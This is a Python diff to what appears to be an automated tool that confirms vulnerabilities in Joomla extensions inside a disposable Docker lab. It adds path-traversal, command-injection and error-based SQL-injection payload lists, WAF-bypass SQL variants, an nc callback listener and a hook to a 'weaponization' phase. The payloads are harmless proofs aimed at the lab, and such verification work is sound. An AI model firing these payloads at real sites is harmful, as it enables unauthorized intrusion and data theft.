@@ -61,7 +61,11 @@ from dataclasses import dataclass, field
 from typing import Callable, List, Optional, Tuple
 
 from .wpverify import (WpVerifyResult, _docker_daemon_ok, _lab_host, _pick_param,
-                       _screenshot_response, _token, _ID_HINTS, _EMAIL_HINTS, _PASS_HINTS)
+                       _screenshot_response, _token, _XssBrowserSession, _ID_HINTS, _EMAIL_HINTS,
+                       _PASS_HINTS, _PATH_HINTS, _CMD_HINTS, _SQLI_HINTS, _URL_HINTS, _XSS_HINTS,
+                       _XML_HINTS, _REDIRECT_HINTS, _FILE_UPLOAD_HINTS,
+                       _redirect_location_is_external)
+from .payload_kb import load_xss_payloads, load_open_redirect_templates
 
 _MYSQL_IMAGE = "mysql:8.0"           # Joomla 5 exige >=8.0.13 -- confirmado en vivo, 5.7 no vale
 _JOOMLA_IMAGE = "joomla:5-apache"
@@ -169,15 +173,28 @@ class _Lab:
         """Espera a que el entrypoint oficial termine SU PROPIA instalacion desatendida (el log
         real dice 'Joomla has been installed' -- se sondea el log en vez de solo el puerto HTTP,
         porque Apache ya responde ANTES de que la instalacion interna termine)."""
+        # Fix: esta rama no hacia nada (ni rompia el bucle, ni registraba, ni aceleraba el
+        # fallo) -- un "ERROR" definitivo en el log (p.ej. credenciales de BD mal generadas,
+        # extension de PHP faltante) hacia esperar los 300s completos (tries*delay) exactamente
+        # igual que si nunca se hubiera mirado el log. Ahora se cuenta cuantos polls CONSECUTIVOS
+        # muestran "ERROR" sin "Joomla has been installed": tras _ERROR_GRACE_POLLS seguidos (un
+        # margen generoso para que un warning transitorio de conexion a la BD en el primer
+        # arranque se resuelva solo), se da por fallida la instalacion y se corta el bucle --
+        # igual de honesto (nunca dice "listo" sin el string real), solo mas rapido ante un
+        # fallo real y permanente.
+        _ERROR_GRACE_POLLS = 5
+        _consecutive_errors = 0
         for _ in range(tries):
             r = self.sh("logs", self.joomla, timeout=10)
             out = (r.stdout or "") + (r.stderr or "")
             if "Joomla has been installed" in out:
                 return True
-            if "ERROR" in out and "Joomla has been installed" not in out:
-                # un error real de instalacion no se va a arreglar esperando mas -- pero se sigue
-                # esperando igual un poco por si es un warning transitorio de conexion a la BD
-                pass
+            if "ERROR" in out:
+                _consecutive_errors += 1
+                if _consecutive_errors >= _ERROR_GRACE_POLLS:
+                    return False
+            else:
+                _consecutive_errors = 0
             time.sleep(delay)
         return False
 
@@ -220,6 +237,46 @@ class _Lab:
         r = self.sh("exec", "-i", self.joomla, "sh", "-c", f"cat > {path}",
                     input_text=content, timeout=timeout)
         return r.returncode == 0
+
+    def find_in_webroot(self, token: str, timeout: float = 15.0) -> Optional[str]:
+        """Analogo a find_in_webroot() en drupalverify.py pero para el webroot de Joomla. A
+        diferencia de Drupal (que siempre guarda ficheros publicos en sites/default/files),
+        Joomla NO tiene una unica carpeta fija para toda subida: el media manager (com_media)
+        usa por defecto 'images/' (la opcion global de configuracion), pero una extension
+        vulnerable puede escribir en su propia carpeta bajo media/<slug>/, components/<slug>/ o
+        cualquier otra ruta del webroot -- se asume esto ultimo (no confirmado en vivo en este
+        desarrollo) y se busca ANCHO (todo /var/www/html) en vez de estrecho como hace Drupal.
+        El token es un string unico de binoracle, asi que el `find` de arbol completo sigue
+        siendo rapido y no arriesga falsos positivos."""
+        r = self.sh("exec", self.joomla, "sh", "-c",
+                   f"find /var/www/html -iname '*{token}*' -type f "
+                   f"2>/dev/null | head -1", timeout=timeout)
+        p = (r.stdout or "").strip()
+        return p or None
+
+    def start_listener(self, timeout: float = 30.0) -> Optional[str]:
+        """Igual que start_listener() en wpverify.py/drupalverify.py: un contenedor 'callback' en
+        la MISMA red del laboratorio, para confirmar SSRF/XXE ciego-OOB por una conexion saliente
+        real registrada con un token unico. Generico -- no depende del CMS."""
+        self.listener = f"binoracle-joomlaverify-{self.tag}-ssrf"
+        r = self.sh("run", "-d", "--name", self.listener, "--network", self.net, "alpine:3.20",
+                   "sh", "-c", "while true; do nc -l -p 8080 >> /var/log/ssrf.log 2>&1; done",
+                   timeout=timeout)
+        if r.returncode != 0:
+            return None
+        self._created.append(("container", self.listener))
+        return self.listener
+
+    def listener_log(self, timeout: float = 10.0) -> str:
+        r = self.sh("exec", self.listener, "cat", "/var/log/ssrf.log", timeout=timeout)
+        return (r.stdout or "") if r.returncode == 0 else ""
+
+    def container_ip(self, name: str, timeout: float = 10.0) -> Optional[str]:
+        r = self.sh("inspect", "-f",
+                   f"{{{{(index .NetworkSettings.Networks \"{self.net}\").IPAddress}}}}",
+                   name, timeout=timeout)
+        ip = (r.stdout or "").strip()
+        return ip or None
 
     def install_extension(self, host_ext_dir: str, slug: str, timeout: float = 90.0) -> bool:
         """Empaqueta la extension (en `host_ext_dir/slug`) como el .zip que Joomla espera subir
@@ -505,6 +562,21 @@ def verify_joomla_account_takeover(
         res.detail = f"error inesperado: {e}"
         return res
     finally:
+        # Fix (2026-12-02, revision profunda): WordPress y las 13 funciones verify_drupal_* SI
+        # llaman a run_weaponization() cuando verified=True; verify_joomla_* nunca lo hacia --
+        # asimetria silenciosa que dejaba a Joomla sin la fase de weaponizacion/evidencia extra
+        # que las demas plataformas si reciben. _boot_wep usa locals().get() (nunca NameError si
+        # boot no llego a asignarse por un fallo temprano, igual que el patron ya usado en
+        # drupalverify.py).
+        _boot_wep = locals().get("boot")
+        if _boot_wep is not None and res.verified and not res.evidence.get("weaponization"):
+            try:
+                from .weaponize import run_weaponization
+                _wep = run_weaponization(_boot_wep, res, step=step)
+                if _wep and _wep.get("technique") not in ("not_applicable", "error", None, ""):
+                    res.evidence["weaponization"] = _wep
+            except Exception:
+                pass
         step("desmontando el laboratorio (contenedores/red)...")
         lab.teardown()
 
@@ -628,8 +700,1806 @@ def verify_joomla_deserialization(
         res.detail = f"error inesperado: {e}"
         return res
     finally:
+        # Mismo fix que verify_joomla_account_takeover (ver su comentario) -- weaponizacion
+        # tampoco se llamaba nunca aqui.
+        _boot_wep = locals().get("boot")
+        if _boot_wep is not None and res.verified and not res.evidence.get("weaponization"):
+            try:
+                from .weaponize import run_weaponization
+                _wep = run_weaponization(_boot_wep, res, step=step)
+                if _wep and _wep.get("technique") not in ("not_applicable", "error", None, ""):
+                    res.evidence["weaponization"] = _wep
+            except Exception:
+                pass
         step("desmontando el laboratorio (contenedores/red)...")
         lab.teardown()
+
+
+def verify_joomla_path_traversal(
+    ext_source_dir: str, slug: str, endpoint: str, http_method: str,
+    parameters, path_param_hint: str = "",
+    on_step: Optional[Callable[[str], None]] = None, budget_s: float = 1200.0,
+) -> WpVerifyResult:
+    """Nueva clase de Joomla ("poco a poco"): equivalente a verify_wordpress_path_traversal/
+    verify_drupal_path_traversal (mismo patron de fichero canario con secreto aleatorio). Planta
+    un secreto en una ruta REAL del sistema de ficheros del contenedor (fuera del docroot, via
+    write_canary -- docker exec directo, no toca la extension ni la base de datos), y confirma
+    que el endpoint lo filtra literal al pedirlo con varias profundidades/codificaciones de
+    '../' -- no una deduccion por status code. Mismo catalogo de variantes que las versiones de
+    WordPress/Drupal (URL-encoded, doble-encoded, backslash, bypass '....//' , null-byte), porque
+    el sistema de ficheros subyacente (Linux) es el mismo; lo unico que cambia es que el usuario
+    que ataca es un usuario Joomla autenticado de bajo privilegio (grupo 'Registered') en vez de
+    un subscriber de WordPress o un usuario autenticado de Drupal.
+
+    Decision de diseño: a diferencia de Drupal (*.routing.yml puede llevar un parametro de RUTA
+    tipo '{uid}' resuelto por el propio enrutador de Symfony, ver _substitute_path_param en
+    drupalverify.py), los componentes/plugins/modulos de Joomla leen la ruta/fichero objetivo
+    casi siempre como un parametro normal de query/POST via JInput (nunca como argumento de
+    metodo inyectado por un router) -- no existe un caso real que justifique portar
+    _substitute_path_param() aqui, y la propia verify_drupal_path_traversal tampoco la usa."""
+    step = on_step or (lambda _m: None)
+    pre = _check_prereqs(ext_source_dir, slug)
+    if pre is not None:
+        return pre
+    res = WpVerifyResult()
+    t0 = time.time()
+
+    path_param = path_param_hint or _pick_param(parameters, _PATH_HINTS)
+    if not path_param:
+        res.detail = "no se identifico el parametro que lleva la ruta/fichero objetivo"
+        res.limitations.append("la verificacion de path-traversal necesita saber que parametro "
+                               "lleva la ruta/nombre de fichero; afina 'parameters' en la "
+                               "hipotesis del LLM o pasalo a mano (path_param_hint)")
+        return res
+
+    lab = _Lab(_token())
+    try:
+        boot = _bootstrap_joomla_lab(lab, ext_source_dir, slug, step, res, t0, budget_s)
+        if boot is None:
+            return res
+
+        secret = secrets.token_hex(16)
+        canary_path = f"/tmp/binoracle_canary_{_token()}.txt"
+        step(f"plantando fichero canario con un secreto aleatorio en {canary_path} (dentro del "
+             f"propio contenedor, fuera del docroot)...")
+        if not lab.write_canary(canary_path, secret):
+            res.detail = f"no se pudo plantar el fichero canario en {canary_path}"
+            return res
+        res.evidence.update({
+            "login_bajo_privilegio": boot.sub_user, "login_bajo_privilegio_password": boot.sub_pass,
+            "path_param": path_param, "canary_path": canary_path, "canary_secret": secret,
+            "metodo": (http_method or "GET").upper(), "endpoint": endpoint,
+        })
+
+        m = (http_method or "GET").upper()
+        rel = canary_path.lstrip("/")
+        depths = (2, 4, 6, 8, 10, 12)
+        attempts = [rel, canary_path]
+        attempts += [("../" * n) + rel for n in depths]
+        attempts += [("..%2f" * n) + rel for n in depths]
+        attempts += [("%2e%2e%2f" * n) + rel for n in depths]
+        attempts += [("%252e%252e%252f" * n) + rel for n in depths]
+        attempts += [("..\\" * n) + rel for n in depths]
+        attempts += [("....//" * n) + rel for n in depths]
+        attempts += [rel + "%00", canary_path + "%00"]
+
+        found = False
+        tried = []
+        first_resp_captured = False
+        for payload_value in attempts:
+            payload = dict(parameters) if isinstance(parameters, dict) else dict.fromkeys(parameters or [], "")
+            payload[path_param] = payload_value
+            step(f"probando {m} {endpoint} con {path_param}={payload_value!r}...")
+            try:
+                resp = boot.sub_sess.request(m, boot.base_url + endpoint,
+                                   data=payload if m != "GET" else None,
+                                   params=payload if m == "GET" else None, timeout=20)
+            except Exception as e:
+                tried.append({"payload": payload_value, "error": str(e)})
+                continue
+            if not first_resp_captured:
+                # recorte del primer intento -- evidencia que lee el bucle de aprendizaje-y-
+                # reintento del LLM cuando nada se confirma (mismo fix aplicado en
+                # verify_drupal_path_traversal/verify_generic_path_traversal).
+                res.evidence["respuesta_muestra_primer_intento"] = (resp.text or "")[:500]
+                first_resp_captured = True
+                _add_shot(boot, boot.base_url + endpoint, m, resp.status_code, resp.text or "",
+                       "petición de control — path traversal", highlight="")
+            tried.append({"payload": payload_value, "status": resp.status_code,
+                          "secret_presente": secret in (resp.text or "")})
+            if secret in (resp.text or ""):
+                found = True
+                res.evidence["payload_ganador"] = payload_value
+                res.evidence["status_code_respuesta"] = resp.status_code
+                res.evidence["respuesta_cuerpo_recorte"] = (resp.text or "")[:500]
+                step(f"VERIFICADO: el secreto plantado aparecio literal en la respuesta con "
+                     f"{path_param}={payload_value!r}.")
+                _add_shot(boot, boot.base_url + endpoint, m, resp.status_code, resp.text or "",
+                       f"VERIFICADO — secreto filtrado con {path_param}={payload_value!r}", highlight=secret)
+                break
+        res.evidence["intentos"] = tried
+        if found:
+            res.verified = True
+            res.ok = True
+            res.detail = (f"PATH TRAVERSAL confirmado: la peticion con {path_param}="
+                          f"{res.evidence['payload_ganador']!r} devolvio el secreto exacto "
+                          f"plantado en {canary_path} (fuera del docroot)")
+        else:
+            res.ok = True
+            res.detail = (f"se probaron {len(tried)} variantes de ruta/codificacion para "
+                          f"{path_param} y ninguna devolvio el secreto plantado -- el traversal "
+                          f"no se confirmo (puede necesitar otra profundidad de '../', otra "
+                          f"codificacion, o el endpoint/parametro no son los reales)")
+        res.evidence["screenshots"] = boot.shots
+        return res
+    except subprocess.TimeoutExpired as e:
+        res.detail = f"timeout de infraestructura: {e}"
+        return res
+    except Exception as e:
+        res.detail = f"error inesperado: {e}"
+        return res
+    finally:
+        # Mismo patron ya aplicado hoy a verify_joomla_account_takeover/verify_joomla_deserialization
+        # (y presente desde el principio en todos los verify_drupal_*): weaponizacion solo se
+        # dispara si verified=True y no se habia anadido ya.
+        _boot_wep = locals().get("boot")
+        if _boot_wep is not None and res.verified and not res.evidence.get("weaponization"):
+            try:
+                from .weaponize import run_weaponization
+                _wep = run_weaponization(_boot_wep, res, step=step)
+                if _wep and _wep.get("technique") not in ("not_applicable", "error", None, ""):
+                    res.evidence["weaponization"] = _wep
+            except Exception:
+                pass
+        step("desmontando el laboratorio (contenedores/red)...")
+        lab.teardown()
+
+
+def verify_joomla_command_injection(
+    ext_source_dir: str, slug: str, endpoint: str, http_method: str,
+    parameters, cmd_param_hint: str = "",
+    on_step: Optional[Callable[[str], None]] = None, budget_s: float = 1200.0,
+) -> WpVerifyResult:
+    """Nueva clase de Joomla ("poco a poco"): equivalente a verify_wordpress_command_injection/
+    verify_drupal_command_injection. Misma prueba dura (el payload pide `$(( a + b ))` para dos
+    numeros aleatorios; si la SUMA, que nunca aparece en el payload enviado, sale en la respuesta,
+    es prueba de ejecucion real de un shell remoto) y el mismo fallback ciego por temporizacion
+    (sleep, exigiendo 2 repeticiones independientes por encima del umbral antes de contar como
+    encontrado) cuando la salida nunca se refleja -- la logica de deteccion no depende del CMS,
+    solo el laboratorio que la rodea."""
+    step = on_step or (lambda _m: None)
+    pre = _check_prereqs(ext_source_dir, slug)
+    if pre is not None:
+        return pre
+    res = WpVerifyResult()
+    t0 = time.time()
+
+    cmd_param = cmd_param_hint or _pick_param(parameters, _CMD_HINTS)
+    if not cmd_param:
+        res.detail = "no se identifico el parametro que llega al comando del sistema"
+        res.limitations.append("la verificacion de command injection necesita saber que "
+                               "parametro llega al comando; afina 'parameters' en la hipotesis "
+                               "del LLM o pasalo a mano (cmd_param_hint)")
+        return res
+
+    lab = _Lab(_token())
+    try:
+        boot = _bootstrap_joomla_lab(lab, ext_source_dir, slug, step, res, t0, budget_s)
+        if boot is None:
+            return res
+
+        a, b = secrets.randbelow(8000) + 1000, secrets.randbelow(8000) + 1000
+        expected = a + b
+        calc = f"$(( {a} + {b} ))"
+        attempts = [
+            f"; echo {calc}", f"| echo {calc}", f"&& echo {calc}", f"|| echo {calc}",
+            f"\necho {calc}\n", f"\r\necho {calc}\r\n",
+            f"`echo {calc}`", f"$(echo {calc})",
+            f"' ; echo {calc} ; '", f'" ; echo {calc} ; "',
+            f"' && echo {calc} && echo '", f'" && echo {calc} && echo "',
+            f"' | echo {calc} #", f'" | echo {calc} #',
+            f";echo${{IFS}}{calc}", f";echo%09{calc}",
+            f"; powershell -c \"{calc}\"", f"| powershell -c \"{calc}\"",
+            f"echo {calc}", calc,
+        ]
+        res.evidence.update({
+            "login_bajo_privilegio": boot.sub_user, "login_bajo_privilegio_password": boot.sub_pass,
+            "cmd_param": cmd_param, "a": a, "b": b, "suma_esperada": expected,
+            "metodo": (http_method or "GET").upper(), "endpoint": endpoint,
+        })
+
+        m = (http_method or "GET").upper()
+        pattern = re.compile(rf"(?<!\d){expected}(?!\d)")
+        found = False
+        tried = []
+        first_resp_captured = False
+        for payload_value in attempts:
+            payload = dict(parameters) if isinstance(parameters, dict) else dict.fromkeys(parameters or [], "")
+            payload[cmd_param] = payload_value
+            step(f"probando {m} {endpoint} con {cmd_param}={payload_value!r}...")
+            try:
+                resp = boot.sub_sess.request(m, boot.base_url + endpoint,
+                                   data=payload if m != "GET" else None,
+                                   params=payload if m == "GET" else None, timeout=20)
+            except Exception as e:
+                tried.append({"payload": payload_value, "error": str(e)})
+                continue
+            if not first_resp_captured:
+                res.evidence["respuesta_muestra_primer_intento"] = (resp.text or "")[:500]
+                first_resp_captured = True
+                _add_shot(boot, boot.base_url + endpoint, m, resp.status_code, resp.text or "",
+                       "petición de control — command injection", highlight="")
+            matched = bool(pattern.search(resp.text or ""))
+            tried.append({"payload": payload_value, "status": resp.status_code, "suma_presente": matched})
+            if matched:
+                found = True
+                res.evidence["payload_ganador"] = payload_value
+                res.evidence["status_code_respuesta"] = resp.status_code
+                res.evidence["respuesta_cuerpo_recorte"] = (resp.text or "")[:500]
+                step(f"VERIFICADO: la respuesta contiene {expected} (={a}+{b}), calculado por un "
+                     f"shell remoto -- ese numero no aparece en el payload enviado.")
+                _add_shot(boot, boot.base_url + endpoint, m, resp.status_code, resp.text or "",
+                          f"VERIFICADO — RCE: suma {expected} en respuesta", highlight=str(expected))
+                break
+        res.evidence["intentos"] = tried
+
+        sleep_evidence = None
+        if not found:
+            step("ninguna variante reflejo la suma; probando blind command injection por "
+                 "temporizacion (sleep)...")
+            base_payload = dict(parameters) if isinstance(parameters, dict) else dict.fromkeys(parameters or [], "")
+            base_payload[cmd_param] = "1"
+            try:
+                t_base0 = time.time()
+                boot.sub_sess.request(m, boot.base_url + endpoint,
+                                      data=base_payload if m != "GET" else None,
+                                      params=base_payload if m == "GET" else None, timeout=20)
+                baseline_s = time.time() - t_base0
+            except Exception:
+                baseline_s = None
+            sleep_n = 6
+            sleep_attempts = [f"; sleep {sleep_n}", f"| sleep {sleep_n}", f"`sleep {sleep_n}`",
+                              f"$(sleep {sleep_n})", f"&& sleep {sleep_n}"]
+            # Mismo estandar de rigor que verify_drupal_command_injection (y que la tecnica
+            # hermana de timing-blind para SQLi): UNA sola medicion de tiempo es ruido de
+            # red/servidor, no prueba -- se exigen 2 repeticiones independientes por encima del
+            # umbral antes de contar como encontrado.
+            for sp in sleep_attempts:
+                payload = dict(parameters) if isinstance(parameters, dict) else dict.fromkeys(parameters or [], "")
+                payload[cmd_param] = sp
+                step(f"probando {m} {endpoint} con {cmd_param}={sp!r} (temporizacion, repeticion 1/2)...")
+                try:
+                    t0_s1 = time.time()
+                    boot.sub_sess.request(m, boot.base_url + endpoint,
+                                          data=payload if m != "GET" else None,
+                                          params=payload if m == "GET" else None,
+                                          timeout=sleep_n + 15)
+                    elapsed_1 = time.time() - t0_s1
+                except Exception:
+                    continue
+                delayed_1 = (baseline_s is not None and elapsed_1 - baseline_s >= sleep_n - 1.5)
+                if not delayed_1:
+                    sleep_evidence = {"payload": sp, "baseline_s": round(baseline_s, 2) if baseline_s else None,
+                                      "elapsed_1_s": round(elapsed_1, 2), "retraso_consistente_2_repeticiones": False}
+                    continue
+                step(f"probando {m} {endpoint} con {cmd_param}={sp!r} (temporizacion, repeticion 2/2 "
+                     f"para descartar ruido)...")
+                try:
+                    t0_s2 = time.time()
+                    boot.sub_sess.request(m, boot.base_url + endpoint,
+                                          data=payload if m != "GET" else None,
+                                          params=payload if m == "GET" else None,
+                                          timeout=sleep_n + 15)
+                    elapsed_2 = time.time() - t0_s2
+                except Exception:
+                    continue
+                delayed_2 = (baseline_s is not None and elapsed_2 - baseline_s >= sleep_n - 1.5)
+                sleep_evidence = {"payload": sp, "baseline_s": round(baseline_s, 2) if baseline_s else None,
+                                  "elapsed_1_s": round(elapsed_1, 2), "elapsed_2_s": round(elapsed_2, 2),
+                                  "retraso_consistente_2_repeticiones": delayed_2}
+                if delayed_2:
+                    found = True
+                    res.evidence["payload_ganador"] = sp
+                    res.evidence["tecnica"] = "blind-timing"
+                    step(f"VERIFICADO (blind/timing): la peticion con {sp!r} tardo "
+                         f"{elapsed_1:.1f}s y {elapsed_2:.1f}s en 2 repeticiones independientes "
+                         f"frente a {baseline_s:.1f}s de control.")
+                    break
+            res.evidence["blind_timing_intento"] = sleep_evidence
+
+        if found:
+            res.verified = True
+            res.ok = True
+            if res.evidence.get("tecnica") == "blind-timing":
+                res.detail = (f"COMMAND INJECTION confirmada (blind/timing): la peticion con "
+                              f"{cmd_param}={res.evidence['payload_ganador']!r} retraso la "
+                              f"respuesta de forma consistente con 'sleep {sleep_n}' ejecutandose "
+                              f"de verdad en un shell remoto")
+            else:
+                res.detail = (f"COMMAND INJECTION confirmada: la peticion con {cmd_param}="
+                              f"{res.evidence['payload_ganador']!r} hizo que el servidor "
+                              f"EJECUTARA {a}+{b} y devolviera {expected} en la respuesta")
+        else:
+            res.ok = True
+            res.detail = (f"se probaron {len(tried)} variantes de inyeccion (aritmetica "
+                          f"reflejada) y de timing ciega para {cmd_param}, y ninguna confirmo la "
+                          f"suma esperada ({a}+{b}={expected}) ni un retraso consistente -- la "
+                          f"inyeccion de comandos no se confirmo")
+        res.evidence["screenshots"] = boot.shots
+        return res
+    except subprocess.TimeoutExpired as e:
+        res.detail = f"timeout de infraestructura: {e}"
+        return res
+    except Exception as e:
+        res.detail = f"error inesperado: {e}"
+        return res
+    finally:
+        _boot_wep = locals().get("boot")
+        if _boot_wep is not None and res.verified and not res.evidence.get("weaponization"):
+            try:
+                from .weaponize import run_weaponization
+                _wep = run_weaponization(_boot_wep, res, step=step)
+                if _wep and _wep.get("technique") not in ("not_applicable", "error", None, ""):
+                    res.evidence["weaponization"] = _wep
+            except Exception:
+                pass
+        step("desmontando el laboratorio (contenedores/red)...")
+        lab.teardown()
+
+
+def verify_joomla_sqli(
+    ext_source_dir: str, slug: str, endpoint: str, http_method: str,
+    parameters, sqli_param_hint: str = "",
+    on_step: Optional[Callable[[str], None]] = None, budget_s: float = 1200.0,
+) -> WpVerifyResult:
+    """Equivalente Joomla de verify_wordpress_sqli/verify_drupal_sqli. Mismas CUATRO tecnicas, de
+    mas a menos dura (ver la version de WordPress para el razonamiento completo):
+    1) error-based (extractvalue/updatexml) en varios contextos de comillas/comentario.
+    2) UNION-based (fuerza bruta de columnas) si error-based no filtro nada.
+    3) boolean-blind diferencial, y 4) time-based blind (SLEEP) como ultimo recurso.
+
+    El laboratorio de Joomla SOLO soporta MySQL en este proyecto (ver `_MYSQL_IMAGE = "mysql:8.0"`
+    arriba) -- a diferencia de drupalverify.py, que tiene una rama PostgreSQL para CVEs reales que
+    solo existen en ese camino de consulta, aqui esa rama no aplica y se omite por completo.
+
+    Ground-truth REAL (mejora deliberada frente a la version Drupal, que solo compara un regex de
+    version contra ruido de baseline sin confirmar nada por consulta directa): antes de atacar, se
+    lee la version REAL del motor MySQL con `lab.mysql_query("SELECT VERSION();")` -- la MISMA
+    tecnica de control que usa verify_joomla_account_takeover para confirmar un account-takeover
+    (releer el estado real por SQL directo en vez de fiarse del codigo HTTP). Un payload
+    error-based/UNION-based solo se considera "ganador" si la cadena de version que aparecio en la
+    respuesta (y que NO estaba en la respuesta de control) coincide con esa version real leida por
+    SQL directo -- no solo "parece una version" por regex, sino que ES la version real confirmada
+    por una fuente independiente del canal HTTP que se esta atacando. Esto cierra un hueco real: un
+    modulo Joomla cualquiera podria imprimir su PROPIO numero de version (p.ej. "8.0.3" de alguna
+    libreria) en la pagina, que un regex ingenuo confundiria con la version del motor; comparar
+    contra la lectura SQL directa elimina ese falso positivo.
+
+    Deliberadamente NO porta `json_key_envelope`/`extra_setup_script` de verify_drupal_sqli: ambos
+    son parches de UN SOLO CVE real de Drupal (CVE-2026-15081/location_selector, un modulo de
+    Views con una forma de inyeccion muy especifica dentro de JSON y una precondicion de
+    campo+nodo+View que solo ese modulo necesitaba) sin equivalente generico conocido en Joomla --
+    anadirlos aqui seria codigo muerto hasta que un CVE real de Joomla los necesite (ver la regla
+    del proyecto: nada hardcodeado a un CVE concreto, y tambien nada especulativo sin caso real)."""
+    step = on_step or (lambda _m: None)
+    pre = _check_prereqs(ext_source_dir, slug)
+    if pre is not None:
+        return pre
+    res = WpVerifyResult()
+    t0 = time.time()
+
+    params_list = list(parameters.keys()) if isinstance(parameters, dict) else list(parameters or [])
+    sqli_param = sqli_param_hint or _pick_param(parameters, _SQLI_HINTS) or (params_list[0] if params_list else "")
+    if not sqli_param:
+        res.detail = "no se identifico el parametro a inyectar"
+        res.limitations.append("la verificacion de SQLi necesita al menos un parametro; afina "
+                               "'parameters' en la hipotesis del LLM o pasalo a mano "
+                               "(sqli_param_hint)")
+        return res
+
+    lab = _Lab(_token())
+    try:
+        boot = _bootstrap_joomla_lab(lab, ext_source_dir, slug, step, res, t0, budget_s)
+        if boot is None:
+            return res
+
+        step("leyendo la version real del motor MySQL por consulta SQL directa "
+             "(ground-truth independiente del canal HTTP que se va a atacar)...")
+        real_version = lab.mysql_query("SELECT VERSION();")
+        if not real_version:
+            res.detail = "no se pudo leer VERSION() real del motor por SQL directo (ground-truth)"
+            return res
+        res.evidence["mysql_version_ground_truth"] = real_version
+        step(f"version real confirmada por SQL directo: {real_version}")
+
+        m = (http_method or "GET").upper()
+        base_params = dict(parameters) if isinstance(parameters, dict) else dict.fromkeys(parameters or [], "1")
+        orig_value = str(base_params.get(sqli_param) or "1")
+
+        def send(val):
+            payload = dict(base_params)
+            payload[sqli_param] = val
+            return boot.sub_sess.request(m, boot.base_url + endpoint,
+                               data=payload if m != "GET" else None,
+                               params=payload if m == "GET" else None, timeout=20)
+
+        res.evidence.update({"login_bajo_privilegio": boot.sub_user,
+                             "login_bajo_privilegio_password": boot.sub_pass,
+                             "sqli_param": sqli_param, "metodo": m, "endpoint": endpoint})
+
+        step("peticion de control (sin inyeccion)...")
+        try:
+            base_resp = send(orig_value)
+        except Exception as e:
+            res.detail = f"la peticion de control fallo: {e}"
+            return res
+        base_len = len(base_resp.text or "")
+        res.evidence["respuesta_control_recorte"] = (base_resp.text or "")[:500]
+        step("capturando pantalla: petición de control SQLi (sin inyección, respuesta base)...")
+        _add_shot(boot, boot.base_url + endpoint, m, base_resp.status_code, base_resp.text or "",
+                  f"Petición de control SQLi ({m} {endpoint}) — sin inyección, respuesta base",
+                  f"SQLi control request ({m} {endpoint}) — no injection, baseline")
+        version_noise = set(re.findall(r"\b\d\.\d{1,2}\.\d{1,3}\b", base_resp.text or ""))
+        contexts = ["'", '"', "", "')", '")']
+        comments = ["-- -", "#"]
+
+        def _is_confirmed_by_ground_truth(new_versions: set) -> Optional[str]:
+            """Solo cuenta como filtrada la version que SI aparece dentro de la cadena real leida
+            por SQL directo (real_version puede traer sufijos, p.ej. '8.0.35-0ubuntu0.22.04.1') --
+            comprobar 'in' en vez de igualdad exacta evita un falso negativo por ese sufijo sin
+            abrir la puerta a un falso positivo (el regex ya exige el patron X.Y.Z completo)."""
+            for v in sorted(new_versions):
+                if v in real_version:
+                    return v
+            return None
+
+        def _waf_expand_sqli_payloads(orig: str, fn: str, ctx: str, cm: str) -> list:
+            """WAF-bypass variants of an error-based SQLi payload. Generic."""
+            base = f"{orig}{ctx} AND {fn}{cm}"
+            variants = [
+                f"{orig}{ctx}/**/AND/**/{fn}{cm}",
+                "".join(c.upper() if i % 2 == 0 else c.lower() for i, c in enumerate(
+                    f"{orig}{ctx} AND {fn}{cm}")),
+                f"{orig}{ctx} AND {fn.replace('extractvalue', '/*!50000extractvalue*/').replace('updatexml', '/*!50000updatexml*/')}{cm}",
+                f"{orig}{ctx}\tAND\t{fn}{cm}",
+                f"{orig}{ctx} AND {fn.replace('0x7e,version()', 'char(126),version()')}{cm}",
+            ]
+            seen = {base}
+            return [v for v in variants if v not in seen and not seen.add(v)][:5]
+
+        step("probando error-based (extractvalue/updatexml) contra la version real (ground-truth)...")
+        error_tried = []
+        error_found = None
+        for ctx in contexts:
+            for fn in ("extractvalue(1,concat(0x7e,version()))", "updatexml(1,concat(0x7e,version()),1)"):
+                for cm in comments:
+                    payload_val = f"{orig_value}{ctx} AND {fn}{cm}"
+                    try:
+                        r = send(payload_val)
+                    except Exception as e:
+                        error_tried.append({"payload": payload_val, "error": str(e)})
+                        continue
+                    new_versions = set(re.findall(r"\b\d\.\d{1,2}\.\d{1,3}\b", r.text or "")) - version_noise
+                    confirmed_v = _is_confirmed_by_ground_truth(new_versions)
+                    error_tried.append({"payload": payload_val, "status": r.status_code,
+                                        "version_nueva": sorted(new_versions),
+                                        "confirmada_por_sql_directo": confirmed_v})
+                    if confirmed_v:
+                        error_found = (payload_val, confirmed_v, r)
+                        break
+                if error_found:
+                    break
+            if error_found:
+                break
+
+        # WAF bypass round when standard payloads failed and budget allows
+        import time as _time_waf_j
+        if not error_found and (budget_s - (_time_waf_j.time() - t0)) > 60:
+            step("error-based estandar fallo — intentando variantes WAF-bypass...")
+            waf_tried = []
+            for ctx in contexts:
+                for fn in ("extractvalue(1,concat(0x7e,version()))",
+                           "updatexml(1,concat(0x7e,version()),1)"):
+                    for cm in comments:
+                        for waf_p in _waf_expand_sqli_payloads(orig_value, fn, ctx, cm):
+                            try:
+                                r = send(waf_p)
+                            except Exception as e:
+                                waf_tried.append({"payload": waf_p, "error": str(e)})
+                                continue
+                            new_versions = (set(re.findall(r"\b\d\.\d{1,2}\.\d{1,3}\b", r.text or ""))
+                                            - version_noise)
+                            confirmed_v = _is_confirmed_by_ground_truth(new_versions)
+                            waf_tried.append({"payload": waf_p, "status": r.status_code,
+                                              "version_nueva": sorted(new_versions),
+                                              "confirmada_por_sql_directo": confirmed_v})
+                            if confirmed_v:
+                                error_found = (waf_p, confirmed_v, r)
+                                break
+                            if (budget_s - (_time_waf_j.time() - t0)) <= 15:
+                                break
+                        if error_found:
+                            break
+                    if error_found:
+                        break
+                if error_found:
+                    break
+            error_tried.extend(waf_tried)
+            if error_found:
+                step("WAF bypass exitoso: variante obfuscada funciono")
+            else:
+                step(f"WAF bypass: {len(waf_tried)} variantes probadas, ninguna filtro la version real")
+
+        if error_found:
+            payload_val, mysql_version, r = error_found
+            res.verified = True
+            res.ok = True
+            res.evidence["tecnica"] = "error-based"
+            res.evidence["payload_ganador"] = payload_val
+            res.evidence["mysql_version_extraida"] = mysql_version
+            res.evidence["status_code_respuesta"] = r.status_code
+            res.evidence["respuesta_cuerpo_recorte"] = (r.text or "")[:500]
+            res.evidence["error_based_intentos"] = error_tried
+            res.detail = (f"SQLI confirmada (error-based): el mensaje de error incluyo la "
+                          f"version real de la base de datos ({mysql_version}), confirmada "
+                          f"independientemente por consulta SQL directa (ground-truth)")
